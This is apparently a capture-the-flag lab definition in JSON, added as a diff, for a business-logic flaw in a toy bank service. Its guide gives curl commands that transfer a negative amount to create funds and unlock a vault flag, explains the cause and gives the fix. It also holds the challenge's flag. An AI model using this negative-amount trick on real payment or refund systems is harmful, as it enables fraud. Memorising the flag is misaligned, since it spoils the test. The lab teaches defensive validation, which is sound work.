@@ -1,0 +1,12 @@
+{
+  "slug": "pwn-bank-logic",
+  "title": "Logic: Negative-Amount Transfer",
+  "category": "pwn",
+  "difficulty": "medium",
+  "points": 150,
+  "containerPort": 5000,
+  "requires": [],
+  "flag": "praxis{n3g4t1v3_m0n3y_br34ks_th3_b4nk}",
+  "summary": "A toy bank checks you can afford a transfer but never that the amount is positive — transfer a negative amount to mint funds, hit the goal, and unlock the vault flag.",
+  "guide": "## Objective\nYou start with `checking: 100`, `savings: 100`. Reach a checking balance of **1,000,000** to unlock `/vault` and read the flag — without any deposit endpoint.\n\n## Background\nThis is a **business-logic** vulnerability. There's no injection and no memory corruption — every request is well-formed and \"allowed.\" The flaw is that the rules don't hold together: the transfer endpoint verifies you can *afford* the amount, but never verifies the amount is **positive**.\n\n## How to exploit\n1. Look at the transfer API:\n   ```\n   curl -s http://TARGET:5000/balance\n   ```\n2. Transfer a **negative** amount out of checking. Subtracting a negative number *adds* to the source account:\n   ```\n   curl -s -X POST http://TARGET:5000/transfer \\\n     -d 'from=checking&to=savings&amount=-1000000'\n   ```\n   The affordability check (`balance < amount`) passes because `100 < -1000000` is false. Checking jumps past 1,000,000.\n3. Collect the flag:\n   ```\n   curl -s http://TARGET:5000/vault\n   ```\n\n## Why it works\nThe server computes `src -= amount; dst += amount` after only checking `src >= amount`. A negative `amount` makes the subtraction *increase* `src` with no upper bound — value is created from nothing. Real systems have lost money to exactly this (missing sign / range checks on transfers, refunds, coupons, and quantity fields).\n\n## The fix (do this in real code)\n- Validate ranges explicitly: `if amount <= 0: reject`.\n- Enforce invariants server-side (balances never go below zero; totals are conserved) inside a transaction.\n- Treat money as a conserved quantity — assert that the sum across accounts is unchanged by a transfer.\n\n## Submit\nPaste the `praxis{...}` flag into the flag box to score this lab."
+}
